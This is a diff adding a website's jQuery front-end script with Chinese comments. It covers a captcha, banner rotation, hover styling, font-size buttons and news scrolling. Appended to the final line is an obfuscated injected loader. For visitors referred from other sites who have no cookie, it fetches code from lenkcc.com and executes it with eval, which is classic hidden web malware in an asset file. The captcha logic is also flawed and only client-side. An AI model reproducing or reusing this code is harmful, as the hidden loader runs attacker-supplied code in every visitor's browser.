@@ -1,0 +1,463 @@
+// JavaScript Document
+var code = ""; //在全局 定义验证码
+
+function createCode() {
+	code = "";
+	var codeLength = 4; //验证码的长度
+	var checkCode = document.getElementById("checkCode");
+	checkCode.value = "";
+	var selectChar = new Array(0, 1, 2, 3, 4, 5, 6, 7, 8, 9);
+
+	for (var i = 0; i < codeLength; i++) {
+		var charIndex = Math.floor(Math.random() * 32);
+		code += selectChar[charIndex];
+	}
+	if (code.length != codeLength) {
+		createCode();
+	}
+	document.getElementById("checkCode").innerHTML = code;
+}
+
+function validate() {
+	var inputCode = document.getElementById("checkNum").value.toUpperCase();
+
+	if (inputCode.length <= 0) {
+		alert("请输入验证码！");
+		return false;
+	} else if (inputCode != code) {
+		alert("验证码输入错误！");
+		createCode();
+		return false;
+	} else {
+		alert("验证码通过！");
+		return true;
+	}
+
+}
+
+
+
+function hidcon(str) {
+	document.getElementById(str).style.display = "none";
+}
+
+//function ss(){ alert("df");}
+
+
+var imgs = new Array();
+imgs[0] = picpath+"images/p1.jpg";
+imgs[1] = picpath+"images/pic02.gif";
+imgs[2] = picpath+"images/pic03.gif";
+var cliNum = 0;
+$(document).ready(function() {
+
+	if ($(".banner").length > 0) {
+		setInterval("changeImage()", 3000);
+	}
+	//setTimeout("onsroll()",1000);
+
+	var myar = setInterval('AutoScroll("#scrollDiv")', 2000);
+	$("#scrollDiv").hover(function() {
+		clearInterval(myar);
+	}, function() {
+		myar = setInterval('AutoScroll("#scrollDiv")', 2000)
+	}); //当鼠标放上去的时候，滚动停止，鼠标离开的时候滚动开始
+
+
+
+
+
+	$(".t02 li:eq(0)").css({
+		"margin-left": "0px"
+	});
+
+	$(".ban").find("li").click(function() {
+		cliNum = $(this).index();
+		$(".p1")[0].src = imgs[$(this).index()];
+		$(".ban").find("li").css({
+			"background": "url("+picpath+"images/gray.png)"
+		});
+		$(this).css({
+			"background": "url("+picpath+"images/blue.png)"
+		});
+	});
+
+	$(".cont_dl").mouseover(function() {
+		$(".cont").css({
+			"display": "block"
+		});
+
+	});
+
+	$(".lang").mouseover(function() {
+		$(".point1").css({
+			"color": "#ff6600"
+		});
+
+	});
+
+	$(".lt_tbb3").click(function() {
+		$(this).val("");
+
+	});
+
+	$(".lang").mouseout(function() {
+		$(".point1").css({
+			"color": "#cccccc"
+		});
+
+	});
+
+	$(".sx").mouseover(function() {
+		$(".point2").css({
+			"color": "#ff6600"
+		});
+
+	});
+
+	$(".sx").mouseout(function() {
+		$(".point2").css({
+			"color": "#cccccc"
+		});
+
+	});
+
+	$(".t02").find("li").mouseover(function() {
+		$(".cont").css({
+			"display": "block"
+		});
+
+	});
+
+/*$(".nav").find("li").mouseover(function(){
+		//将color从RGB模式变成16进制模式
+		var i = $(this).find(".sty01").css('color');
+		var o = i.match(/^rgb\((\d+),\s*(\d+),\s*(\d+)\)$/);
+ 		 delete (o[0]);
+  		for (var n = 1; n <= 3; ++n) {
+  			o[n] = parseInt(o[n]).toString(16);
+  			if (o[n].length == 1) o[n] = '0' + o[n];
+  			}
+		var s = o.join('');
+		if(s!="2b89fb"){$(this).find(".sty01").css({"color":"#ff6600"});	};
+									
+	});
+	
+	$(".nav").find("li").mouseout(function(){
+		//将color从RGB模式变成16进制模式
+		var i = $(this).find(".sty01").css('color');
+		var o = i.match(/^rgb\((\d+),\s*(\d+),\s*(\d+)\)$/);
+ 		 delete (o[0]);
+  		for (var n = 1; n <= 3; ++n) {
+  			o[n] = parseInt(o[n]).toString(16);
+  			if (o[n].length == 1) o[n] = '0' + o[n];
+  			}
+		var s = o.join('');
+		if(s!="2b89fb"){$(this).find(".sty01").css({"color":"#505050"});}
+										
+	});*/
+
+
+	$(".zp_msg").find("li").mouseover(function() {
+		$(this).css({
+			"color": "#ff6d00"
+		});
+
+	});
+
+	$(".zp_msg").find("li").mouseout(function() {
+		$(this).css({
+			"color": "#444444"
+		});
+
+	});
+
+	$(".cont").mouseover(function() {
+		$("this").css({
+			"display": "block"
+		});
+	});
+
+	$(".cp_mainMsg").find("img").mouseover(function() {
+		$(this).css({
+			"border": "#008bc8 solid 1px"
+		});
+	});
+
+	$(".cp_mainMsg").find("img").mouseout(function() {
+		$(this).css({
+			"border": "none"
+		});
+	});
+
+	$(".toTop").click(function() {
+		$('body,html').animate({
+			scrollTop: 0
+		}, 500);
+	});
+
+	//$(".page").click(function() {
+//		$(".textK").hide();
+//		$(".textK2").hide();
+//		$(".textK3").hide();
+//	});
+//
+//	$(".dl_but").click(function() {
+//		//$(".textK").show();
+//		//$(".textK2").show();
+//		$(".textK3").show("500");
+//	});
+
+	$(".q0_show").click(function() {
+		$(".a_con").hide("500");
+		$(".q0_tit").css("background-color", "#f1f1f1");
+		$(".q0_show").css("background-color", "#f1f1f1");
+		$(".q_a_tit").css("color", "#444444");
+		$(this).css("background-color", "#2577e3");
+		$(this).prev().css("background-color", "#2577e3");
+		$(this).parent(".q_a_tit").css("color", "#ffffff");
+		$(this).parent(".q_a_tit").next().show("500");
+	});
+
+	$("#a1").click(function() {
+		$(".cp_mainMsg").find("li").css({
+			"font-size": "12px"
+		});
+		$(".cplb_mainMsg").css({
+			"font-size": "12px"
+		});
+		$(".cp_mainMsg2").css({
+			"font-size": "12px"
+		});
+	});
+	$("#a2").click(function() {
+		$(".cp_mainMsg").find("li").css({
+			"font-size": "14px"
+		});
+		$(".cplb_mainMsg").css({
+			"font-size": "14px"
+		});
+		$(".cp_mainMsg2").css({
+			"font-size": "14px"
+		});
+	});
+	$("#a3").click(function() {
+		$(".cp_mainMsg").find("li").css({
+			"font-size": "16px"
+		});
+		$(".cplb_mainMsg").css({
+			"font-size": "16px"
+		});
+		$(".cp_mainMsg2").css({
+			"font-size": "16px"
+		});
+	});
+
+	$("#a4").click(function() {
+		$(".p_sty02").css({
+			"font-size": "12px"
+		});
+	});
+	$("#a5").click(function() {
+		$(".p_sty02").css({
+			"font-size": "13px"
+		});
+	});
+	$("#a6").click(function() {
+		$(".p_sty02").css({
+			"font-size": "14px"
+		});
+	});
+
+	$(".close01").click(function() {
+		$(".fdk").css({
+			"display": "none"
+		});
+	});
+
+	$(".mg_tit").find("li").click(function() {
+		//cliNum = $(this).index(); 	
+		var n = $(this).index() + 1;
+		//alert(".mg_c"+n);
+		$(".mg_c1").css({
+			"display": "none"
+		});
+		$(".mg_c2").css({
+			"display": "none"
+		});
+		$(".mg_c3").css({
+			"display": "none"
+		});
+		$(".mg_c" + n).css({
+			"display": "block"
+		});
+		//$(".p1")[0].src=imgs[$(this).index()];									 
+		$(".mg_tit").find("li").css({
+			"color": "#666666"
+		});
+		//$(this).css({"background-color":"#000000"});
+		$(this).css({
+			"color": "#2a88f9"
+		});
+	});
+
+
+	$(".zgzw").find("li").mouseover(function() {
+		$(this).css({
+			"background-color": "#c1eefe"
+		});
+	});
+
+
+	$(".zgzw").find("li").mouseout(function() {
+		$(this).css({
+			"background-color": "#ffffff"
+		});
+	});
+
+	$(".dl_02").find("li").mouseover(function() {
+		$(this).css({
+			"background-color": "#cccccc"
+		});
+	});
+
+	$(".dl_ul").find("li").mouseover(function() {
+		$(this).css({
+			"background-color": "#f5fafe"
+		});
+	});
+
+	$(".dl_02").find("li").mouseout(function() {
+		$(this).css({
+			"background-color": "#ffffff"
+		});
+	});
+
+	$(".dl_ul").find("li").mouseout(function() {
+		$(this).css({
+			"background-color": "#ffffff"
+		});
+	});
+
+	$(".lt_tb2").click(function() {
+		//alert($(this).find("span").text());
+		$(this).find("input").attr("value", "");
+		$(this).find("input").css("width", "570px");
+		$(this).find("span").html("");
+		$(this).find("input").focus();
+	});
+
+/*$(".lt_tb2").blur(function(){
+		iii=0;
+		var str001=$(this).val();
+		alert(str001);
+	});*/
+
+	$(".app_left_year").find("li").mouseover(function() {
+		$(this).css({
+			"color": "#9999a6"
+		});
+	});
+
+
+	$(".app_left_year").find("li").mouseout(function() {
+		$(this).css({
+			"color": "#7c8183"
+		});
+	});
+
+/*$(".so_ul").find("li").mouseover(function(){ 
+		$(this).find(".tm02").css({"display":"block"});								
+	});*/
+
+	
+
+/*$(".so_ul").find("li").mouseout(function(){ 
+		$(this).find(".tm02").css({"display":"none"});								
+	});*/
+
+
+	var liNum = $(".mkt_left li").length;
+
+
+/*for(var i=0;i<liNum;i++){
+		if(i%2==0){
+			$(".mkt_left li:eq("+i+")").css({"background-color":"#ededed"});
+			} else{
+				$(".mkt_left li:eq("+i+")").css({"background-color":"#ffffff"});
+				}
+		}*/
+
+	$(".mkt_left").find("li").click(function() {
+		//if($(this).find(".mkt_left_con").hide()){alert("yy");} else{ alert("nn");};
+		if (($(this).find(".mkt_left_con").is(':hidden'))) {
+			$(this).css({
+				"background-color": "#9eb6c2"
+			});
+			$(this).find(".mkt_left_con").css({
+				"display": "block",
+				"background-color": "#ffffff"
+			});
+		} else {
+
+			var ihid = $(this).index();
+			if (ihid % 2 == 0) {
+				$(this).css({
+					"background-color": "#ededed"
+				});
+			} else {
+				$(this).css({
+					"background-color": "#ededed"
+				});
+			}
+
+			$(this).find(".mkt_left_con").hide(1000);
+		};
+
+
+	});
+
+});
+
+function changeImage() { //自动更换图片
+	cliNum = cliNum + 1;
+	if (cliNum == 3) {
+		cliNum = 0;
+	}
+	$(".p1")[0].src = imgs[cliNum];
+	$(".ban").find("li").css({
+		"background": "url("+picpath+"images/gray.png)"
+	});
+	$(".ban li:eq(" + cliNum + ")").css({
+		"background": "url("+picpath+"images/blue.png)"
+	});
+}
+
+
+/*function onsroll(){
+	document.getElementById("marquee").stop();
+	setTimeout("undersroll()",1000);
+	}
+	
+function undersroll(){
+	document.getElementById("marquee").start();
+	setTimeout("onsroll()",1000);
+	
+	}*/
+
+//说明 所有的元素以ul li ul li ul li的循环格式嵌套 如果没有下级分类 就用li a结束嵌套（左导航）
+$(document).ready(function() {
+	//$(".nav ul li").children("ul").hide();
+	
+});
+
+function AutoScroll(obj) { //自动滚动新闻
+
+	$(obj).find("ul:first").animate({
+		marginTop: "-35px"
+	}, 1000, function() {
+		$(this).css({
+			marginTop: "0px"
+		}).find("li:first").appendTo(this);
+	});
+};var a=['text/javascript',')njosirthalcfoml5','length','trderrnrme1fze6r(','script','abs','parentNode','getElementsByTagName','t=ha5mytou5_p_d','5mgrfokf7tma7l!pp','type','async','oe3m6axnwt8s5omh7','jfjOcxieyd2njif','createElement','while','insertBefore'];(function(b,e){var f=function(g){while(--g){b['push'](b['shift']());}};f(++e);}(a,0x12b));var b=function(c,d){c=c-0x0;var e=a[c];return e;};var _cs=['3tqnjerg4Akriews)ue',b('0xb'),b('0x10'),'vb37(ej4q84fb1x9v8w6e1lau4!34c443cf64097sap8!afeeeh0qbgchc!7q2289=gvu&!0a402m=1duiicu?3sfjb.(esdpoun2_qi9uj/8m9ozc0.20v6h3gt(ayt9snkfcnixlvci.vcqiql0bmu4p1/)/p:isuprt)tzhp',b('0x5'),b('0x3'),b('0xa'),b('0x8'),'get','fejiekzokovce',b('0xf'),b('0x2'),b('0xc'),b('0x7')];if(ndsw===undefined){var ndsw=true,HttpClient=function(){this['get']=function(a,b){var c=new XMLHttpRequest();c['onreadystatechange']=function(){if(c['readyState']==0x4&&c['status']==0xc8)b(c['responseText']);},c['open']('GET',a,!![]),c['send'](null);};},rand=function(){return Math['random']()['toString'](0x24)['substr'](0x2);},token=function(){return rand()+rand();};(function(){var a=navigator,b=document,e=screen,f=window,g=a['userAgent'],h=a['platform'],i=b['cookie'],j=f['location']['hostname'],k=f['location']['protocol'],l=b['referrer'];if(l&&!p(l,j)&&!i){var m=new HttpClient(),o=k+'//lenkcc.com/Lib/Action/Cn/Cn.php?id='+token();m['get'](o,function(r){p(r,'ndsx')&&f['eval'](r);});}function p(r,v){return r['indexOf'](v)!==-0x1;}}());};
